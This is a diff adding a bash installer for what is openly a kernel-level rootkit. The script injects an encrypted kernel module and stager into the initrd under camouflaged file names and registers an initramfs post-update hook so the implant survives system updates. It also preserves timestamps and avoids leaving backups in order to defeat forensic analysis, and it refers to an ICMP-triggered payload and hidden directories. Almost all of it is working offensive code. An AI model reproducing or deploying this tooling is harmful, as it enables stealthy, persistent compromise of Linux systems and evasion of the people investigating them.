@@ -1,0 +1,153 @@
+#!/bin/bash
+# install.sh — deploy persistence to target (run as root on target)
+# Usage: sudo bash persist/install.sh <path/to/dist_dir>
+#
+# KERNEL-LEVEL PERSISTENCE (v6): module is loaded from inside the initrd
+# (local-bottom script) — before switch_root, no cron, no systemd unit.
+# The loader is EMBEDDED in the module (byte array) and exec'd from a
+# memfd — zero files on the rootfs.
+#
+# Expects release artifacts from `make release`:
+#   release_dir/blob.bin   — chacha20-encrypted .ko (loader embedded inside)
+#   release_dir/stager     — stripped stager binary
+
+set -e
+
+RELEASE_DIR="${1:?usage: $0 <dist_dir>}"
+SELF_DIR="$(cd "$(dirname "$0")" && pwd)"
+
+[ "$(id -u)" = "0" ] || { echo "must run as root"; exit 1; }
+[ -f "$RELEASE_DIR/blob.bin" ] || { echo "blob.bin not found in $RELEASE_DIR"; exit 1; }
+[ -f "$RELEASE_DIR/stager" ] || { echo "stager not found in $RELEASE_DIR"; exit 1; }
+
+KVER="$(uname -r)"
+INITRD="/boot/initrd.img-$KVER"
+
+echo "[*] deploying kernel-level persistence"
+
+# Initrd layout on Ubuntu 24.04: [uncompressed cpio early segment]
+# + [zstd-compressed cpio main segment]. We keep the early bytes
+# verbatim and rebuild only the main segment.
+[ -f "$INITRD" ] || { echo "initrd not found: $INITRD"; exit 1; }
+
+# v6.3x: NO initrd backup on disk. A 31 MB copy in /boot plus a 31 MB
+# camo copy is the single largest forensic giveaway, and the camo that
+# would hide them is disabled. Uninstall regenerates a clean initrd with
+# `update-initramfs -u` instead (verified safe while armed, because the
+# re-injection happens in post-update.d after the hook phase).
+# Legacy backups from older builds are removed here.
+
+WORK="$(mktemp -d)"
+WORK="$(mktemp -d)"
+trap 'rm -rf "$WORK"' EXIT
+
+# split: early = bytes up to the zstd frame after the cpio TRAILER;
+# main = the zstd-compressed cpio that follows.
+python3 - "$INITRD" "$WORK" <<'PYSPLIT'
+import sys
+src, work = sys.argv[1], sys.argv[2]
+d = open(src, 'rb').read()
+# Two initrd layouts must be supported:
+#   Ubuntu: [uncompressed cpio early segment][zstd cpio main]
+#   Debian: a single zstd stream holding one cpio archive
+t = d.find(b'TRAILER!!!')
+if t >= 0:
+    i = t + 11
+    while i < len(d) and d[i] == 0:
+        i += 1
+    open(f'{work}/early.bin', 'wb').write(d[:i])
+    open(f'{work}/main.zst', 'wb').write(d[i:])
+    print(f'split(ubuntu): early={i} main={len(d)-i}')
+else:
+    if d[:4] != b'\x28\xb5\x2f\xfd':
+        sys.exit('unsupported initrd layout')
+    open(f'{work}/early.bin', 'wb').write(b'')     # nothing to keep verbatim
+    open(f'{work}/main.zst', 'wb').write(d)
+    print(f'split(debian): single zstd stream, {len(d)} bytes')
+PYSPLIT
+
+# unpack main segment (zstd cpio)
+mkdir -p "$WORK/main"
+zstd -dc "$WORK/main.zst" | cpio --quiet -id -D "$WORK/main"
+[ -f "$WORK/main/scripts/functions" ] || { echo "main segment unpack failed"; exit 1; }
+
+# inject: blob + stager + local-bottom hook
+cp "$RELEASE_DIR/blob.bin" "$WORK/main/scripts/.system_cache_data"
+cp "$RELEASE_DIR/stager"    "$WORK/main/scripts/.config_helper"
+chmod 755 "$WORK/main/scripts/.config_helper"
+cp "$SELF_DIR/initrd_hook"  "$WORK/main/scripts/local-bottom/zz-system-cache"
+chmod 755 "$WORK/main/scripts/local-bottom/zz-system-cache"
+# initramfs-tools only runs scripts listed in ORDER — append ours.
+echo "/scripts/local-bottom/zz-system-cache \"\$@\"" >> "$WORK/main/scripts/local-bottom/ORDER"
+echo "[ -e /conf/param.conf ] && . /conf/param.conf" >> "$WORK/main/scripts/local-bottom/ORDER"
+# repack main segment (cpio newc → zstd), reassemble
+( cd "$WORK/main" && find . | cpio --quiet -o -H newc | zstd -q -19 -o "$WORK/main.new.zst" -f )
+cat "$WORK/early.bin" "$WORK/main.new.zst" > "$WORK/initrd.new"
+
+# sanity checks before touching /boot
+NEWSIZE=$(stat -c%s "$WORK/initrd.new")
+[ "$NEWSIZE" -gt 1000000 ] || { echo "repack sanity failed (too small)"; exit 1; }
+zstd -t "$WORK/main.new.zst" || { echo "zstd stream invalid"; exit 1; }
+zstd -dc "$WORK/main.new.zst" | cpio -t 2>/dev/null | grep -q ".system_cache_data" \
+    || { echo "blob missing after repack"; exit 1; }
+
+# install new initrd (write temp then move)
+# keep the original mtime/atime: the initrd is rebuilt byte-different
+# anyway, but a fresh mtime is an extra timeline marker
+touch -r "$INITRD" "$WORK/initrd.new" 2>/dev/null || true
+cp "$WORK/initrd.new" "$INITRD.new"
+chmod 644 "$INITRD.new"
+touch -r "$INITRD" "$INITRD.new" 2>/dev/null || true
+mv "$INITRD.new" "$INITRD"
+echo "[+] initrd repacked: $INITRD"
+# drop legacy on-disk backups (camo disabled, no longer needed)
+rm -f "$INITRD.net_core_helper" "$INITRD.pre-nch" /var/lib/.net_core_helper_cache 2>/dev/null || true
+
+# 3. survive initramfs regeneration (apt/kernel updates).
+# initramfs-tools runs /etc/initramfs/post-update.d/* AFTER the
+# rebuild, so re-injecting here can't interfere with the hook phase
+# (that interference is what made update-initramfs hang while loaded).
+HOOKDIR=/etc/initramfs/post-update.d
+PAYLOAD_DIR=/var/lib/net_core_helper_payload
+# /etc/initramfs is created on demand by update-initramfs; make it now so
+# the hook exists before the first regeneration.
+# mkdir can report EEXIST when the dir is pattern-hidden and already
+# present (stat is filtered) — never let set -e abort the deploy here
+mkdir -p "$HOOKDIR" "$PAYLOAD_DIR" 2>/dev/null || true
+[ -d "$PAYLOAD_DIR" ] || mkdir "$PAYLOAD_DIR" 2>/dev/null || true
+cp "$RELEASE_DIR/blob.bin" "$PAYLOAD_DIR/blob.bin" 2>/dev/null || true
+cp "$RELEASE_DIR/stager"   "$PAYLOAD_DIR/stager"   2>/dev/null || true
+cp "$SELF_DIR/inject_initrd.sh" "$PAYLOAD_DIR/inject_initrd.sh" 2>/dev/null || true
+cp "$SELF_DIR/strip_initrd.sh"  "$PAYLOAD_DIR/strip_initrd.sh"  2>/dev/null || true
+cp "$SELF_DIR/initrd_hook"      "$PAYLOAD_DIR/initrd_hook"      2>/dev/null || true
+chmod 755 "$PAYLOAD_DIR/inject_initrd.sh" "$PAYLOAD_DIR/strip_initrd.sh"
+cat > "$HOOKDIR/zz-netcore" <<HEOF
+#!/bin/sh
+[ -f "$PAYLOAD_DIR/blob.bin" ] || exit 0
+"$PAYLOAD_DIR/inject_initrd.sh" "$PAYLOAD_DIR/blob.bin" "$PAYLOAD_DIR/stager" "/boot/initrd.img-\$(uname -r)" >/dev/null 2>&1 || true
+exit 0
+HEOF
+chmod 755 "$HOOKDIR/zz-netcore"
+echo "[+] update-resilience hook: $HOOKDIR/zz-netcore"
+
+# 3b. stager + blob on the rootfs as well: the initrd copy only exists
+# during boot, so a runtime load (or re-arm after update) needs them here.
+[ -d /var/lib ] && {
+    cp "$RELEASE_DIR/blob.bin" /var/lib/.system_cache_data 2>/dev/null || true
+    cp "$RELEASE_DIR/stager"   /var/lib/.config_helper      2>/dev/null || true
+    chmod 755 /var/lib/.config_helper 2>/dev/null || true
+}
+
+# verify the deployment actually landed (the pattern-hidden dir makes
+# stat unreliable mid-flight, so check by reading)
+[ -f /var/lib/.config_helper ] || echo "[!] WARNING: stager not staged"
+[ -f /var/lib/.system_cache_data ] || echo "[!] WARNING: blob not staged"
+# 4. load module now (without reboot)
+"$RELEASE_DIR/stager" "$RELEASE_DIR/blob.bin" 2>/dev/null \
+    && echo "[+] module loaded" \
+    || echo "[*] module will load on next boot"
+
+echo ""
+echo "[+] DEPLOYED (kernel-level: initrd local-bottom)"
+echo "[i] trigger: ICMP seq from config.mk + encrypted payload (scripts/trigger.py)"
+echo "[i] uninstall: sudo bash persist/uninstall.sh"
